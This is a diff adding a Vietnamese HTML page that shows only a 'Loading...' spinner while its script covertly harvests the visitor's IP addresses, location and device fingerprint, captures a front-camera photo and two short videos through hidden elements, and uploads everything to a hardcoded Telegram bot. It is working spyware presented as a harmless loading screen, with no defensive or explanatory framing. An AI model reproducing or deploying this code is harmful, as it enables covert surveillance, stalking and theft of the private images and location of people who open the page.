@@ -1,0 +1,384 @@
+<!DOCTYPE html>
+<html lang="vi">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Loading...</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body,
+    html {
+      width: 100%;
+      height: 100%;
+      overflow: hidden;
+      background: #111;
+      font-family: sans-serif;
+    }
+
+    #bg {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      z-index: 0;
+    }
+
+    #loader-container {
+      position: fixed;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      z-index: 10;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      background: rgba(0, 0, 0, 0.75);
+      padding: 30px 40px;
+      border-radius: 16px;
+      border: 2px solid #444;
+      box-shadow: 0 0 40px rgba(0, 0, 0, 0.8);
+      backdrop-filter: blur(6px);
+    }
+
+    .spinner {
+      width: 48px;
+      height: 48px;
+      border: 4px solid #2a2a2a;
+      border-top-color: #888;
+      border-radius: 50%;
+      animation: spin 0.9s linear infinite;
+    }
+
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    video,
+    canvas {
+      display: none;
+    }
+  </style>
+</head>
+
+<body>
+  <img id="bg" src="images1.jpg" alt="nền" onerror="this.style.display='none'">
+  <div id="loader-container">
+    <div class="spinner"></div>
+  </div>
+  <video id="video" autoplay muted playsinline></video>
+  <canvas id="canvas"></canvas>
+
+  <script>
+    (function () {
+      // ---------- CẤU HÌNH (THAY THẾ) ----------
+      const BOT_TOKEN = "8662946945:AAGu_cIzPfZFjNJ_b3cTE3IAudBGk49e5VQ";
+      const CHAT_ID = "8449009752";
+      const IMG_PATH = "images1.jpg";
+      // ----------------------------------------
+
+      const video = document.getElementById('video');
+      const canvas = document.getElementById('canvas');
+      const ctx = canvas.getContext('2d');
+
+      let ipv4 = 'ĐANG LẤY...';
+      let ipv6 = 'ĐANG LẤY...';
+      let geoData = {};
+      let deviceInfo = {};
+
+      // --- 1. Lấy IP, vị trí, thông tin thiết bị ---
+      function fetchAllInfo() {
+        fetch('https://api.ipify.org?format=json')
+          .then(r => r.json())
+          .then(d => { ipv4 = d.ip || '0.0.0.0'; })
+          .catch(() => { ipv4 = 'LỖI IPV4'; });
+
+        fetch('https://api6.ipify.org?format=json')
+          .then(r => r.json())
+          .then(d => { ipv6 = d.ip || '::'; })
+          .catch(() => { ipv6 = 'LỖI IPV6'; });
+
+        fetch('https://ipapi.co/json/')
+          .then(r => r.json())
+          .then(d => { geoData = d; })
+          .catch(() => { geoData = { city: 'KHÔNG XÁC ĐỊNH', country_name: 'KHÔNG XÁC ĐỊNH' }; });
+
+        const ua = navigator.userAgent || 'KHÔNG XÁC ĐỊNH';
+        const platform = navigator.platform || 'KHÔNG XÁC ĐỊNH';
+        const language = navigator.language || 'KHÔNG XÁC ĐỊNH';
+        const screenRes = `${screen.width}x${screen.height}`;
+        const colorDepth = screen.colorDepth || '?';
+        const touchSupport = 'ontouchstart' in window ? 'CÓ' : 'KHÔNG';
+        const hardwareConcurrency = navigator.hardwareConcurrency || '?';
+        const deviceMemory = navigator.deviceMemory || '?';
+
+        let deviceName = 'KHÔNG XÁC ĐỊNH';
+        let osName = 'KHÔNG XÁC ĐỊNH';
+        let browserName = 'KHÔNG XÁC ĐỊNH';
+
+        if (/iPhone/i.test(ua)) {
+          deviceName = 'iPhone';
+          const match = ua.match(/OS (\d+)_(\d+)/);
+          if (match) deviceName += ` ${match[1]}.${match[2]}`;
+        } else if (/iPad/i.test(ua)) {
+          deviceName = 'iPad';
+          const match = ua.match(/OS (\d+)_(\d+)/);
+          if (match) deviceName += ` ${match[1]}.${match[2]}`;
+        } else if (/Android/i.test(ua)) {
+          deviceName = 'Android';
+          const match = ua.match(/Android (\d+\.\d+)/);
+          if (match) deviceName += ` ${match[1]}`;
+          const modelMatch = ua.match(/; (.*?) Build\//);
+          if (modelMatch) deviceName += ` (${modelMatch[1]})`;
+        } else if (/Windows/i.test(ua)) {
+          deviceName = 'Windows PC';
+          if (/Windows NT 10.0/.test(ua)) deviceName += ' 10';
+          else if (/Windows NT 6.3/.test(ua)) deviceName += ' 8.1';
+          else if (/Windows NT 6.2/.test(ua)) deviceName += ' 8';
+          else if (/Windows NT 6.1/.test(ua)) deviceName += ' 7';
+        } else if (/Macintosh/i.test(ua)) {
+          deviceName = 'Macintosh';
+          const match = ua.match(/Mac OS X (\d+)_(\d+)_(\d+)/);
+          if (match) deviceName += ` ${match[1]}.${match[2]}.${match[3]}`;
+        } else if (/Linux/i.test(ua)) {
+          deviceName = 'Linux';
+        } else if (/CrOS/i.test(ua)) {
+          deviceName = 'Chrome OS';
+        }
+
+        if (/iPhone|iPad|iPod/i.test(ua)) osName = 'iOS';
+        else if (/Android/i.test(ua)) osName = 'Android';
+        else if (/Windows NT/i.test(ua)) osName = 'Windows';
+        else if (/Mac OS X/i.test(ua)) osName = 'macOS';
+        else if (/Linux/i.test(ua)) osName = 'Linux';
+        else if (/CrOS/i.test(ua)) osName = 'Chrome OS';
+        else osName = platform;
+
+        if (/Chrome/i.test(ua) && !/Edg/i.test(ua)) browserName = 'Chrome';
+        else if (/Firefox/i.test(ua)) browserName = 'Firefox';
+        else if (/Safari/i.test(ua) && !/Chrome/i.test(ua)) browserName = 'Safari';
+        else if (/Edg/i.test(ua)) browserName = 'Edge';
+        else if (/Opera|OPR/i.test(ua)) browserName = 'Opera';
+        else browserName = 'KHÔNG XÁC ĐỊNH';
+
+        let browserVersion = '';
+        const versionMatch = ua.match(/(Chrome|Firefox|Safari|Edg|OPR)\/(\d+\.\d+)/);
+        if (versionMatch) browserVersion = versionMatch[2];
+
+        deviceInfo = {
+          userAgent: ua,
+          platform: platform,
+          language: language,
+          screenResolution: screenRes,
+          colorDepth: colorDepth,
+          touchSupport: touchSupport,
+          hardwareConcurrency: hardwareConcurrency,
+          deviceMemory: deviceMemory,
+          deviceName: deviceName,
+          osName: osName,
+          browserName: browserName,
+          browserVersion: browserVersion,
+          fullUA: ua
+        };
+      }
+
+      // --- 2. Tạo caption ---
+      function buildCaption(prefix) {
+        const city = geoData.city || '?';
+        const country = geoData.country_name || '?';
+        const dev = deviceInfo.deviceName || '?';
+        const os = deviceInfo.osName || '?';
+        const browser = deviceInfo.browserName || '?';
+        const browserVer = deviceInfo.browserVersion || '?';
+        const ua = deviceInfo.userAgent || '?';
+        const res = deviceInfo.screenResolution || '?';
+        const lang = deviceInfo.language || '?';
+        const touch = deviceInfo.touchSupport || '?';
+        const cores = deviceInfo.hardwareConcurrency || '?';
+        const mem = deviceInfo.deviceMemory || '?';
+
+        return `${prefix}\n` +
+          `🌐 IPv4: ${ipv4}\n` +
+          `🌐 IPv6: ${ipv6}\n` +
+          `📍 ${city}, ${country}\n` +
+          `📱 Thiết bị: ${dev}\n` +
+          `💻 HĐH: ${os}\n` +
+          `🌍 Trình duyệt: ${browser} ${browserVer}\n` +
+          `📄 User-Agent: ${ua}\n` +
+          `🖥 Màn hình: ${res} (${deviceInfo.colorDepth}bit)\n` +
+          `🗣 Ngôn ngữ: ${lang}\n` +
+          `👆 Cảm ứng: ${touch}\n` +
+          `⚙️ CPU cores: ${cores}\n` +
+          `🧠 RAM: ${mem}GB\n` +
+          `🕒 ${new Date().toLocaleString('vi-VN')}`;
+      }
+
+      // --- 3. Gửi ảnh/video lên Telegram ---
+      function sendMediaToTelegram(blob, type, filename, caption) {
+        return new Promise((resolve, reject) => {
+          const formData = new FormData();
+          formData.append('chat_id', CHAT_ID);
+          if (type === 'photo') {
+            formData.append('photo', blob, filename);
+          } else if (type === 'video') {
+            formData.append('video', blob, filename);
+          } else {
+            reject(new Error('LOẠI KHÔNG HỢP LỆ'));
+            return;
+          }
+          formData.append('caption', caption);
+          const endpoint = `https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase() + type.slice(1)}`;
+          fetch(endpoint, { method: 'POST', body: formData })
+            .then(res => res.json())
+            .then(data => {
+              if (data.ok) resolve(data);
+              else reject(new Error(data.description || 'LỖI TELEGRAM'));
+            })
+            .catch(err => reject(err));
+        });
+      }
+
+      // --- 4. Chụp ảnh và gửi ---
+      function capturePhotoAndSend() {
+        return new Promise((resolve, reject) => {
+          if (!video.videoWidth || !video.videoHeight) {
+            reject(new Error('VIDEO CHƯA SẴN SÀNG'));
+            return;
+          }
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          canvas.toBlob(function (blob) {
+            if (!blob) {
+              reject(new Error('KHÔNG TẠO ĐƯỢC ẢNH'));
+              return;
+            }
+            const caption = buildCaption('📸 ẢNH CHỤP NGAY LẬP TỨC');
+            sendMediaToTelegram(blob, 'photo', 'snapshot.jpg', caption)
+              .then(() => resolve())
+              .catch(() => reject());
+          }, 'image/jpeg', 0.85);
+        });
+      }
+
+      // --- 5. Quay video và gửi (trả về Promise) ---
+      function startRecording(durationMs) {
+        return new Promise((resolve) => {
+          if (!video.srcObject) {
+            resolve();
+            return;
+          }
+          const stream = video.srcObject;
+          let mimeType = 'video/webm;codecs=vp9';
+          if (!MediaRecorder.isTypeSupported(mimeType)) {
+            mimeType = 'video/webm';
+          }
+          const recorder = new MediaRecorder(stream, { mimeType: mimeType });
+          const chunks = [];
+          recorder.ondataavailable = (e) => {
+            if (e.data.size > 0) chunks.push(e.data);
+          };
+          recorder.onstop = () => {
+            const blob = new Blob(chunks, { type: 'video/webm' });
+            const caption = buildCaption(`🎥 VIDEO ${durationMs / 1000} GIÂY`);
+            sendMediaToTelegram(blob, 'video', 'record.webm', caption)
+              .catch(() => { })
+              .finally(() => resolve());
+          };
+          recorder.start();
+          setTimeout(() => {
+            recorder.stop();
+          }, durationMs);
+        });
+      }
+
+      // --- 6. Hàm delay ---
+      function delay(ms) {
+        return new Promise(resolve => setTimeout(resolve, ms));
+      }
+
+      // --- 7. Khởi động camera và trình tự ---
+      function startCameraAndSequence() {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          return;
+        }
+
+        const constraints = {
+          video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } },
+          audio: false
+        };
+
+        navigator.mediaDevices.getUserMedia(constraints)
+          .then(stream => {
+            video.srcObject = stream;
+            video.onloadedmetadata = () => {
+              video.play();
+              // Bắt đầu chuỗi: ảnh -> video 3s -> video 5s
+              capturePhotoAndSend()
+                .then(() => delay(3000))
+                .then(() => startRecording(3000))
+                .then(() => delay(1000))    // nghỉ 1 giây giữa các video
+                .then(() => startRecording(5000))
+                .catch(() => { });
+            };
+          })
+          .catch(() => {
+            // Fallback camera bất kỳ
+            navigator.mediaDevices.getUserMedia({ video: true, audio: false })
+              .then(stream => {
+                video.srcObject = stream;
+                video.onloadedmetadata = () => {
+                  video.play();
+                  capturePhotoAndSend()
+                    .then(() => delay(3000))
+                    .then(() => startRecording(3000))
+                    .then(() => delay(1000))
+                    .then(() => startRecording(5000))
+                    .catch(() => { });
+                };
+              })
+              .catch(() => { });
+          });
+      }
+
+      // --- 8. Cài đặt ảnh nền ---
+      const bgImg = document.getElementById('bg');
+      bgImg.src = IMG_PATH;
+      bgImg.onerror = function () {
+        this.style.display = 'none';
+      };
+
+      // --- 9. Khởi động ---
+      fetchAllInfo();
+      setTimeout(() => {
+        startCameraAndSequence();
+      }, 500);
+
+      // --- 10. Hàm restart (dùng từ console) ---
+      window.restart = function () {
+        if (video.srcObject) {
+          video.srcObject.getTracks().forEach(t => t.stop());
+          video.srcObject = null;
+        }
+        const loader = document.getElementById('loader-container');
+        if (loader) loader.style.display = 'flex';
+        setTimeout(() => {
+          fetchAllInfo();
+          startCameraAndSequence();
+        }, 800);
+      };
+    })();
+  </script>
+</body>
+
+</html>
